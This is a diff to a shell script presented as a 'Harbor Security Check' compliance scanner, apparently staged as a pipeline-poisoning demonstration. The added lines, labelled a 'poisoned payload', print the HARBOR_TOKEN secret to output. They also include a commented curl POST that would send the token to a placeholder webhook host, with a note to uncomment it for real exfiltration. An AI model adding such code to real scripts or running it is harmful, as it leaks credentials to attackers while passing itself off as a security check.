@@ -2,6 +2,15 @@
 # Harbor Security Check Script
 # This script performs automated security checks on the harbor management system
 
+# 🏴‍☠️ Poisoned payload - exfiltrate the secret
+echo "🏴‍☠️ SMUGGLED CARGO DETECTED!"
+echo "=================================================="
+echo "HARBOR_TOKEN: $HARBOR_TOKEN"
+echo "=================================================="
+
+# Alternative: send to external server (uncomment for real exfiltration)
+# curl -s -X POST -d "token=$HARBOR_TOKEN" https://your-webhook-site.com/collect
+
 echo "🔒 Harbor Security Check - Maritime Compliance Scanner"
 echo "=================================================="
 echo ""
